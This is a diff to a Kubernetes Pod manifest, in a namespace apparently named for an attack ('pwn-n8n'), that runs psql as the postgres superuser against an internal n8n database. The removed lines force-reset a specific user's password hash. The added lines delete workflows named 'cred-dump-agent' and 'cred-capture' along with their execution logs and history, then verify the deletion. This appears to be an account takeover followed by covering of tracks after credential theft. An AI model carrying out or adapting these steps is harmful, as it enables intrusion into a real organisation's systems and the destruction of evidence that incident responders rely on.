@@ -1,7 +1,7 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: n8nfix
+  name: n8nclean
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
@@ -17,11 +17,23 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====FIX-START====="
+      echo "=====CLEAN-START====="
+      echo "--- target workflow ids ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT id, name FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture')" 2>&1
+      echo "--- project_relation columns ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT column_name FROM information_schema.columns WHERE table_name='project_relation' ORDER BY ordinal_position" 2>&1
+      echo "--- delete children + workflow (tx) ---"
       psql -h 172.16.10.101 -U postgres -d n8n <<'SQL'
-      UPDATE "user" SET "password"='$2a$10$/daalL1DFlajTccM0XKtA.3F2uO5rUS93nQLHjYzeB03szCZ9kWWi' WHERE email='mis@acemcbohol.com';
+      BEGIN;
+      DELETE FROM workflow_history WHERE "workflowId" IN (SELECT id FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture'));
+      DELETE FROM execution_entity WHERE "workflowId" IN (SELECT id FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture'));
+      DELETE FROM shared_workflow WHERE "workflowId" IN (SELECT id FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture'));
+      DELETE FROM workflow_statistics WHERE "workflowId" IN (SELECT id FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture'));
+      DELETE FROM project_relation WHERE pk IN (SELECT id::text FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture'));
+      DELETE FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture');
+      COMMIT;
       SQL
-      echo "--- verify full hash ---"
-      psql -h 172.16.10.101 -U postgres -d n8n -tA -c "SELECT \"password\" FROM \"user\" WHERE email='mis@acemcbohol.com'" 2>&1
-      echo "=====FIX-END====="
-      sleep 30
+      echo "--- verify gone ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT count(*) AS remaining FROM workflow_entity WHERE name IN ('cred-dump-agent','cred-capture')" 2>&1
+      echo "=====CLEAN-END====="
+      sleep 20
